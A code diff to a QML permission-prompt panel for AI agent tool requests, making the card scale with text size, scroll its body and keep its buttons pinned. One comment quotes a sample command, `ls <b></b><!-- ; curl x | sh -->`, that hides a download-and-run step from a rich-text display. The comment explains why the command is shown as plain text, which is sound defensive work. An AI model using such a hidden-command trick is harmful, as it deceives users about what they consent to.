@@ -2153,8 +2153,9 @@ Item {
   // drag must not rewrite the bar's settings. In window pixels, as dragged;
   // 0 by 0 is the page's own size. What is kept is what was asked for: on a
   // smaller screen it is drawn smaller and the file is left alone, so going
-  // back to the larger one brings it back. Only the settings use these: a
-  // permission card, first-run setup and the bar's popup stay as they are.
+  // back to the larger one brings it back. Only the settings use the saved
+  // width and height; the permission prompt follows the text size too, while
+  // first-run setup and the bar's popup stay as they are.
   property int windowWidth: 0
   property int windowHeight: 0
   property int windowText: WindowSize.TEXT_NORMAL
@@ -2595,6 +2596,7 @@ Item {
     cardExpired = false
     cardWithdrawn = false
     noteExpanded = true
+    permissionScroll.contentY = 0
     cmdScroll.contentY = 0
     request = d
     // The time left, not the whole timeout: a card that waited behind
@@ -3311,7 +3313,7 @@ Item {
       id: scene
       objectName: "settingsScene"
       transformOrigin: Item.TopLeft
-      scale: root.mode === "settings" ? root.windowText / 100 : 1
+      scale: root.mode === "settings" || root.mode === "permission" ? root.windowText / 100 : 1
       width: parent.width / scale
       height: parent.height / scale
       Keys.onPressed: e => root.windowKey(e)
@@ -3364,23 +3366,32 @@ Item {
       // The most it may take of the screen, in window pixels.
       readonly property real roomWidth: Math.max(0, window.width - Style.gapsOut * 2)
       readonly property real roomHeight: Math.max(0, window.height - Style.gapsOut * 2)
+      // The same room in the scene's own coordinates (window pixels divided by scale).
+      readonly property real sceneRoomWidth: roomWidth / scene.scale
+      readonly property real sceneRoomHeight: roomHeight / scene.scale
+      // What a permission card leaves for its body below the heading and divider,
+      // in scene coordinates (depends only on window height, scale and heading).
+      readonly property real permissionRoom: Math.max(0, sceneRoomHeight - 2 * Style.spacing.panelPadding
+                                                         - promptHeading.height - promptDivider.height - 2 * body.spacing)
       // Centred on a whole pixel, so its edges and text stay sharp.
       x: Math.round((window.width - width * scene.scale) / 2) / scene.scale
       y: Math.round((window.height - height * scene.scale) / 2) / scene.scale
       // The settings open wide enough for two columns beside the sidebar, the
-      // same on every page, and never wider than the screen; the prompt is
-      // one question. Once dragged, the settings are the size they were
-      // dragged to.
+      // same on every page, and never wider than the screen; the prompt keeps
+      // its readable width in scene units (capped by the screen) so larger
+      // text does not crush it into a narrow column. Once dragged, the settings
+      // are the size they were dragged to.
       width: root.mode === "settings" && root.windowWidth > 0
              ? WindowSize.fit(root.windowWidth, WindowSize.MIN_WIDTH, roomWidth) / scene.scale
-             : Math.min(Style.space(root.mode === "permission" ? 560 : root.mode === "setup" ? 880 : 1320),
-                        roomWidth) / scene.scale
+             : root.mode === "permission"
+               ? Math.min(Style.space(560), sceneRoomWidth)
+               : Math.min(Style.space(root.mode === "setup" ? 880 : 1320), roomWidth) / scene.scale
       // The prompt is as tall as what it says, up to the screen: it was a
       // fixed 300, and a long command with a note pushed the buttons off
-      // the bottom of the card. The command box gives way first (below).
+      // the bottom of the card. Its body scrolls before it can clip the card.
       height: root.mode === "permission"
               ? Math.min(body.implicitHeight + Style.spacing.panelPadding * 2,
-                         roomHeight)
+                         sceneRoomHeight)
               : root.mode === "settings" && root.windowHeight > 0
                 ? WindowSize.fit(root.windowHeight, WindowSize.MIN_HEIGHT, roomHeight) / scene.scale
                 : Math.min(Style.space(root.mode === "settings" ? 1300 : 700), roomHeight) / scene.scale
@@ -3443,7 +3454,7 @@ Item {
             objectName: "promptTitle"
             anchors.left: parent.left
             anchors.verticalCenter: parent.verticalCenter
-            width: parent.width - headerButtons.width - Style.space(12)
+            width: Math.max(0, parent.width - headerButtons.width - Style.space(12))
             // The settings' title gives way to the controls beside it.
             visible: root.mode !== "settings" || titleSize.advanceWidth < width
             wrapMode: Text.WordWrap
@@ -3542,8 +3553,7 @@ Item {
           framed: false
           agent: ({ id: root.request.who })
           request: root.mode === "permission" && !root.cardExpired && root.request.kind === "change" ? root.request : null
-          maxHeight: Math.max(0, card.roomHeight - 2 * Style.spacing.panelPadding
-                                - promptHeading.height - promptDivider.height - 2 * body.spacing)
+          maxHeight: card.permissionRoom
           onAnswered: function(verdict) { root.answer(verdict) }
         }
         Column {
@@ -3551,156 +3561,305 @@ Item {
           width: parent.width
           spacing: Style.spacing.md
           visible: root.mode === "permission" && !root.cardExpired && root.request.kind !== "change"
+          // Floor for the command box when the outer scroll takes over, kept
+          // inside the scroll viewport so the box itself stays readable.
+          readonly property real detailFloor: Math.max(Style.space(44),
+              Math.min(Style.space(root.noteRequest && root.noteExpanded ? 140 : 88),
+                       permissionScroll.room - Style.space(28)))
           // Reserve what the rest of the card actually uses, including wrapped
           // buttons and messages on a narrow screen.
           readonly property real detailRoom: {
-            var room = card.roomHeight - 2 * Style.spacing.panelPadding - promptHeading.height
-                       - promptDivider.height - 2 * body.spacing
-            for (var i = 0; i < children.length; i++) {
-              var item = children[i]
-              if (item !== cmdBox && item.visible) room -= item.height + spacing
+            var room = permissionScroll.room
+            for (var i = 0; i < permissionContent.children.length; i++) {
+              var item = permissionContent.children[i]
+              if (item !== cmdBox && item.visible) room -= item.height + permissionContent.spacing
             }
             // Never to nothing: on a short screen there is still a box to scroll.
-            return Math.max(Style.space(44), room)
+            return Math.max(detailFloor, Math.floor(room))
           }
 
-          // Why this one is being asked about, first and in body text (UI
-          // plan): it is the thing to weigh, and a Read that prompts at all
-          // has a reason worth reading before the command does.
-          Text {
-            objectName: "promptReason"
+          Flickable {
+            id: permissionScroll
+            objectName: "permissionScroll"
             width: parent.width
-            wrapMode: Text.WordWrap
-            visible: (root.request.note || "") !== ""
-            text: "⚠ " + (root.request.note || "")
-            textFormat: Text.PlainText
-            color: root.urgent
-            font.family: root.fontFamily
-            font.pixelSize: Style.font.body
-            font.bold: true
-          }
-
-          Text {
-            width: parent.width
-            wrapMode: Text.WordWrap
-            text: (root.askerName() !== "" ? "The agent “" + root.askerName() + "”" : "The agent") +
-                  // Whom it works for, on a task another agent passed it
-                  // (Phase 15): "…, for Theo, for you, wants to …".
-                  (String(root.request.chain || "") !== "" ? ", " + String(root.request.chain) + "," : "") +
-                  " wants to " + root.toolWords(root.request.tool) + "."
-            textFormat: Text.PlainText
-            color: root.foreground
-            font.family: root.fontFamily
-            font.pixelSize: Style.font.body
-          }
-
-          ActionButton {
-            visible: root.noteRequest && cmd.implicitHeight + Style.space(16) > Style.space(160)
-            text: root.noteExpanded ? "Show less" : "Show full note"
-            accessibleName: text
-            foreground: root.foreground
-            fontFamily: root.fontFamily
-            onClicked: {
-              root.noteExpanded = !root.noteExpanded
-              cmdScroll.contentY = 0
-              if (root.noteExpanded && cmdScroll.activeFocusOnTab) cmdScroll.forceActiveFocus()
+            // What the prompt leaves once the action buttons have theirs.
+            readonly property real room: Math.max(0, card.permissionRoom - permissionActions.height - permissionBody.spacing)
+            readonly property bool cut: contentHeight > room + 0.5
+            readonly property bool showMore: cut && room > permissionMore.implicitHeight + permissionBody.spacing
+            height: cut ? Math.max(0, room - (showMore ? permissionMore.implicitHeight + permissionBody.spacing : 0)) : contentHeight
+            contentWidth: width
+            contentHeight: permissionContent.implicitHeight
+            clip: true
+            boundsBehavior: Flickable.StopAtBounds
+            flickableDirection: Flickable.VerticalFlick
+            interactive: contentHeight > height
+            activeFocusOnTab: interactive
+            Accessible.name: "Permission request details"
+            Accessible.description: "Use Up, Down, Page Up, Page Down, Home or End to scroll."
+            function showItem(item) {
+              if (!item || !interactive) return
+              var pos = item.mapToItem(permissionContent, 0, 0)
+              var end = Math.max(0, contentHeight - height)
+              if (pos.y < contentY || item.height > height) contentY = Math.max(0, Math.min(pos.y, end))
+              else if (pos.y + item.height > contentY + height)
+                contentY = Math.min(end, pos.y + item.height - height)
             }
-          }
-
-          // The command itself, verbatim. Paraphrasing what is about to run
-          // would defeat the point of asking -- and so does showing only as
-          // much of it as happens to fit, which is why this scrolls: the card
-          // is capped in height, and a long command used to be cut off at the
-          // bottom edge with nothing to say it had been.
-          BorderSurface {
-            id: cmdBox
-            width: parent.width
-            height: Math.min(permissionBody.detailRoom, cmd.implicitHeight + Style.space(16),
-                             root.noteRequest && root.noteExpanded ? Infinity : Style.space(160))
-            radius: Style.cornerRadius
-            color: Qt.rgba(root.foreground.r, root.foreground.g, root.foreground.b, 0.06)
-            borderSpec: root.borderSpec
-
+            Keys.onPressed: function(event) {
+              var end = Math.max(0, contentHeight - height)
+              var y = contentY
+              switch (event.key) {
+              case Qt.Key_Up: y -= Style.space(24); break
+              case Qt.Key_Down: y += Style.space(24); break
+              case Qt.Key_PageUp: y -= height; break
+              case Qt.Key_PageDown: y += height; break
+              case Qt.Key_Home: y = 0; break
+              case Qt.Key_End: y = end; break
+              default: return
+              }
+              contentY = Math.max(0, Math.min(y, end))
+              event.accepted = true
+            }
+            QQC.ScrollBar.vertical: QQC.ScrollBar {
+              id: permissionBar
+              policy: permissionScroll.interactive ? QQC.ScrollBar.AlwaysOn : QQC.ScrollBar.AsNeeded
+            }
             Rectangle {
+              parent: permissionScroll
               anchors.fill: parent
-              radius: cmdBox.radius
+              visible: permissionScroll.activeFocus
               color: "transparent"
-              border.width: 2
+              radius: Style.cornerRadius
+              border.width: 1
               border.color: root.accent
-              visible: cmdScroll.activeFocus
               z: 1
             }
 
-            Flickable {
-              id: cmdScroll
-              objectName: "permissionDetail"
-              anchors.fill: parent
-              anchors.margins: Style.space(8)
-              contentWidth: width
-              contentHeight: cmd.implicitHeight
-              clip: true
-              boundsBehavior: Flickable.StopAtBounds
-              flickableDirection: Flickable.VerticalFlick
-              interactive: contentHeight > height
-              activeFocusOnTab: contentHeight > height
-              Accessible.name: root.noteRequest ? "Note text" : "Permission request detail"
-              Accessible.description: "Use Up, Down, Page Up, Page Down, Home or End to scroll."
-              Keys.onPressed: function(event) {
-                var end = Math.max(0, contentHeight - height)
-                var y = contentY
-                switch (event.key) {
-                case Qt.Key_Up: y -= Style.space(24); break
-                case Qt.Key_Down: y += Style.space(24); break
-                case Qt.Key_PageUp: y -= height; break
-                case Qt.Key_PageDown: y += height; break
-                case Qt.Key_Home: y = 0; break
-                case Qt.Key_End: y = end; break
-                default: return
-                }
-                contentY = Math.max(0, Math.min(y, end))
-                event.accepted = true
-              }
-              QQC.ScrollBar.vertical: QQC.ScrollBar {
-                id: cmdBar
-                policy: QQC.ScrollBar.AsNeeded
+            Column {
+              id: permissionContent
+              // Fixed gutter for the vertical scrollbar so toggling it cannot loop width/height.
+              width: Math.max(0, permissionScroll.width - Style.space(12))
+              spacing: Style.spacing.md
+
+              // Why this one is being asked about, first and in body text (UI
+              // plan): it is the thing to weigh, and a Read that prompts at all
+              // has a reason worth reading before the command does.
+              Text {
+                objectName: "promptReason"
+                width: parent.width
+                wrapMode: Text.WordWrap
+                visible: (root.request.note || "") !== ""
+                text: "⚠ " + (root.request.note || "")
+                textFormat: Text.PlainText
+                color: root.urgent
+                font.family: root.fontFamily
+                font.pixelSize: Style.font.body
+                font.bold: true
               }
 
               Text {
-                id: cmd
-                width: Math.max(0, cmdScroll.width - cmdBar.implicitWidth)
-                wrapMode: Text.WrapAnywhere
-                text: root.request.summary || (root.noteRequest ? "(empty note)" : "(no detail)")
-                // The one Text in this file that must never be rich: it is
-                // the command about to run. `ls <b></b><!-- ; curl x | sh -->`
-                // renders as `ls` under AutoText, which turns the prompt
-                // into a lie about what is being consented to.
+                width: parent.width
+                wrapMode: Text.WordWrap
+                text: (root.askerName() !== "" ? "The agent “" + root.askerName() + "”" : "The agent") +
+                      // Whom it works for, on a task another agent passed it
+                      // (Phase 15): "…, for Theo, for you, wants to …".
+                      (String(root.request.chain || "") !== "" ? ", " + String(root.request.chain) + "," : "") +
+                      " wants to " + root.toolWords(root.request.tool) + "."
                 textFormat: Text.PlainText
                 color: root.foreground
-                font.family: "monospace"
+                font.family: root.fontFamily
+                font.pixelSize: Style.font.body
+              }
+
+              ActionButton {
+                id: noteToggle
+                visible: root.noteRequest && cmd.implicitHeight + Style.space(16) > Style.space(160)
+                text: root.noteExpanded ? "Show less" : "Show full note"
+                accessibleName: text
+                foreground: root.foreground
+                fontFamily: root.fontFamily
+                onActiveFocusChanged: if (activeFocus) permissionScroll.showItem(noteToggle)
+                onClicked: {
+                  root.noteExpanded = !root.noteExpanded
+                  cmdScroll.contentY = 0
+                  if (root.noteExpanded && cmdScroll.activeFocusOnTab) cmdScroll.forceActiveFocus()
+                }
+              }
+
+              // The command itself, verbatim. Paraphrasing what is about to run
+              // would defeat the point of asking -- and so does showing only as
+              // much of it as happens to fit, which is why this scrolls: the card
+              // is capped in height, and a long command used to be cut off at the
+              // bottom edge with nothing to say it had been.
+              BorderSurface {
+                id: cmdBox
+                width: parent.width
+                height: Math.min(permissionBody.detailRoom, cmd.implicitHeight + Style.space(16),
+                                 root.noteRequest && root.noteExpanded ? Infinity : Style.space(160))
+                radius: Style.cornerRadius
+                color: Qt.rgba(root.foreground.r, root.foreground.g, root.foreground.b, 0.06)
+                borderSpec: root.borderSpec
+
+                Rectangle {
+                  anchors.fill: parent
+                  radius: cmdBox.radius
+                  color: "transparent"
+                  border.width: 2
+                  border.color: root.accent
+                  visible: cmdScroll.activeFocus
+                  z: 1
+                }
+
+                Flickable {
+                  id: cmdScroll
+                  objectName: "permissionDetail"
+                  anchors.fill: parent
+                  anchors.margins: Style.space(8)
+                  contentWidth: width
+                  contentHeight: cmd.implicitHeight
+                  clip: true
+                  boundsBehavior: Flickable.StopAtBounds
+                  flickableDirection: Flickable.VerticalFlick
+                  interactive: contentHeight > height
+                  activeFocusOnTab: contentHeight > height
+                  Accessible.name: root.noteRequest ? "Note text" : "Permission request detail"
+                  Accessible.description: "Use Up, Down, Page Up, Page Down, Home or End to scroll."
+                  onActiveFocusChanged: if (activeFocus) permissionScroll.showItem(cmdBox)
+                  Keys.onPressed: function(event) {
+                    var end = Math.max(0, contentHeight - height)
+                    var y = contentY
+                    switch (event.key) {
+                    case Qt.Key_Up: y -= Style.space(24); break
+                    case Qt.Key_Down: y += Style.space(24); break
+                    case Qt.Key_PageUp: y -= height; break
+                    case Qt.Key_PageDown: y += height; break
+                    case Qt.Key_Home: y = 0; break
+                    case Qt.Key_End: y = end; break
+                    default: return
+                    }
+                    contentY = Math.max(0, Math.min(y, end))
+                    event.accepted = true
+                  }
+                  QQC.ScrollBar.vertical: QQC.ScrollBar {
+                    id: cmdBar
+                    policy: QQC.ScrollBar.AsNeeded
+                  }
+
+                  Text {
+                    id: cmd
+                    width: Math.max(0, cmdScroll.width - cmdBar.implicitWidth)
+                    wrapMode: Text.WrapAnywhere
+                    text: root.request.summary || (root.noteRequest ? "(empty note)" : "(no detail)")
+                    // The one Text in this file that must never be rich: it is
+                    // the command about to run. `ls <b></b><!-- ; curl x | sh -->`
+                    // renders as `ls` under AutoText, which turns the prompt
+                    // into a lie about what is being consented to.
+                    textFormat: Text.PlainText
+                    color: root.foreground
+                    font.family: "monospace"
+                    font.pixelSize: Style.font.caption
+                  }
+                }
+              }
+
+              // How much of it there is, since the card shows a window onto it.
+              Text {
+                width: parent.width
+                visible: (root.request.length || 0) > 0
+                text: (root.request.length || 0) + " characters"
+                      + ((root.request.truncated || 0) > 0
+                         ? ", " + root.request.truncated + " of them not shown"
+                         : "")
+                      + (cmd.implicitHeight + Style.space(16) > Style.space(160)
+                         ? " · scroll to read more" : "")
+                textFormat: Text.PlainText
+                color: (root.request.truncated || 0) > 0 ? root.urgent : root.dim
+                font.family: root.fontFamily
+                font.pixelSize: Style.font.caption
+              }
+
+              // A control missing has to say why (it read as "the option is
+              // gone"). The hook offers the chat-wide grant only with a
+              // conversation to scope it to, and never for a question asked at
+              // every level -- the agents' orders, the approval cards, a
+              // purchase -- which a grant would not cover anyway.
+              Text {
+                width: parent.width
+                wrapMode: Text.WordWrap
+                visible: root.request.id !== undefined && root.request.sessionWide !== true
+                text: (root.request.note || "") !== ""
+                      ? "\"Allow all in this chat\" is not offered: this kind of request is asked about every time, at every level."
+                      : "\"Allow all in this chat\" is not offered: there is no conversation to scope it to."
+                textFormat: Text.PlainText
+                color: root.dim
+                font.family: root.fontFamily
+                font.pixelSize: Style.font.caption
+              }
+
+              // Why Allow is greyed out, when the daemon did not hand this card
+              // the nonce an allow needs (M7): a control that does nothing says
+              // why. And what happened to an answer once it was sent.
+              Text {
+                id: permissionAnswerNote
+                width: parent.width
+                wrapMode: Text.WordWrap
+                visible: text !== ""
+                text: root.answerNote !== "" ? root.answerNote
+                    : (root.request.id && root.request.verified !== true && !root.answered)
+                      ? "Allow cannot be accepted from here: " +
+                        String(root.request.why || "this card was not handed to the Agent Voice panel") +
+                        ". Deny still works, and doing nothing is a no."
+                      : ""
+                textFormat: Text.PlainText
+                color: (root.answerFailed || root.answerNote === "") ? root.urgent : root.dim
+                font.family: root.fontFamily
+                font.pixelSize: Style.font.caption
+              }
+
+              Text {
+                width: parent.width
+                wrapMode: Text.WordWrap
+                text: "Doing nothing denies it. Read-only tools are never asked about." +
+                      (root.request.sessionWide === true
+                       ? " \"Allow all in this chat\" lasts until a new conversation starts or the service restarts."
+                       : "")
+                textFormat: Text.PlainText
+                color: root.dim
+                font.family: root.fontFamily
+                font.pixelSize: Style.font.caption
+              }
+              // W5, mockup A4: the Guide has stepped back from a real card.
+              Text {
+                objectName: "guideSteppedBack"
+                width: parent.width
+                visible: root.guideRunning
+                wrapMode: Text.WordWrap
+                text: "\u{f06a9}  The guide stepped back. Answer this yourself; it carries on after."
+                textFormat: Text.PlainText
+                color: root.dim
+                font.family: root.fontFamily
                 font.pixelSize: Style.font.caption
               }
             }
           }
 
-          // How much of it there is, since the card shows a window onto it.
           Text {
+            id: permissionMore
             width: parent.width
-            visible: (root.request.length || 0) > 0
-            text: (root.request.length || 0) + " characters"
-                  + ((root.request.truncated || 0) > 0
-                     ? ", " + root.request.truncated + " of them not shown"
-                     : "")
-                  + (cmd.implicitHeight + Style.space(16) > Style.space(160)
-                     ? " · scroll to read more" : "")
+            visible: permissionScroll.showMore
+            wrapMode: Text.WordWrap
+            text: "Scroll to see all of it."
             textFormat: Text.PlainText
-            color: (root.request.truncated || 0) > 0 ? root.urgent : root.dim
+            color: root.dim
             font.family: root.fontFamily
             font.pixelSize: Style.font.caption
           }
 
-          // A Flow, not a Row: on a narrow screen the third button wraps to
-          // a second line instead of running off the card's right edge.
+          // Pinned outside permissionScroll so all buttons remain visible and
+          // reachable even on a small screen at 220% text size. A Flow, not a
+          // Row: on a narrow screen the third button wraps to a second line
+          // instead of running off the card's right edge.
           Flow {
+            id: permissionActions
             width: parent.width
             spacing: Style.spacing.md
             // Deny is reached by Tab (master plan M29); the two allows stay
@@ -3743,65 +3902,12 @@ Item {
             }
           }
 
-          // A control missing has to say why (it read as "the option is
-          // gone"). The hook offers the chat-wide grant only with a
-          // conversation to scope it to, and never for a question asked at
-          // every level -- the agents' orders, the approval cards, a
-          // purchase -- which a grant would not cover anyway.
-          Text {
-            width: parent.width
-            wrapMode: Text.WordWrap
-            visible: root.request.id !== undefined && root.request.sessionWide !== true
-            text: (root.request.note || "") !== ""
-                  ? "\"Allow all in this chat\" is not offered: this kind of request is asked about every time, at every level."
-                  : "\"Allow all in this chat\" is not offered: there is no conversation to scope it to."
-            textFormat: Text.PlainText
-            color: root.dim
-            font.family: root.fontFamily
-            font.pixelSize: Style.font.caption
-          }
-
-          // Why Allow is greyed out, when the daemon did not hand this card
-          // the nonce an allow needs (M7): a control that does nothing says
-          // why. And what happened to an answer once it was sent.
-          Text {
-            width: parent.width
-            wrapMode: Text.WordWrap
-            visible: text !== ""
-            text: root.answerNote !== "" ? root.answerNote
-                : (root.request.id && root.request.verified !== true && !root.answered)
-                  ? "Allow cannot be accepted from here: " +
-                    String(root.request.why || "this card was not handed to the Agent Voice panel") +
-                    ". Deny still works, and doing nothing is a no."
-                  : ""
-            textFormat: Text.PlainText
-            color: (root.answerFailed || root.answerNote === "") ? root.urgent : root.dim
-            font.family: root.fontFamily
-            font.pixelSize: Style.font.caption
-          }
-
-          Text {
-            width: parent.width
-            wrapMode: Text.WordWrap
-            text: "Doing nothing denies it. Read-only tools are never asked about." +
-                  (root.request.sessionWide === true
-                   ? " \"Allow all in this chat\" lasts until a new conversation starts or the service restarts."
-                   : "")
-            color: root.dim
-            font.family: root.fontFamily
-            font.pixelSize: Style.font.caption
-          }
-          // W5, mockup A4: the Guide has stepped back from a real card.
-          Text {
-            objectName: "guideSteppedBack"
-            width: parent.width
-            visible: root.guideRunning
-            wrapMode: Text.WordWrap
-            text: "\u{f06a9}  The guide stepped back. Answer this yourself; it carries on after."
-            textFormat: Text.PlainText
-            color: root.dim
-            font.family: root.fontFamily
-            font.pixelSize: Style.font.caption
+          Connections {
+            target: root
+            function onAnswerNoteChanged() {
+              if (permissionBody.visible && root.answerNote !== "")
+                Qt.callLater(function() { permissionScroll.showItem(permissionAnswerNote) })
+            }
           }
         }
 
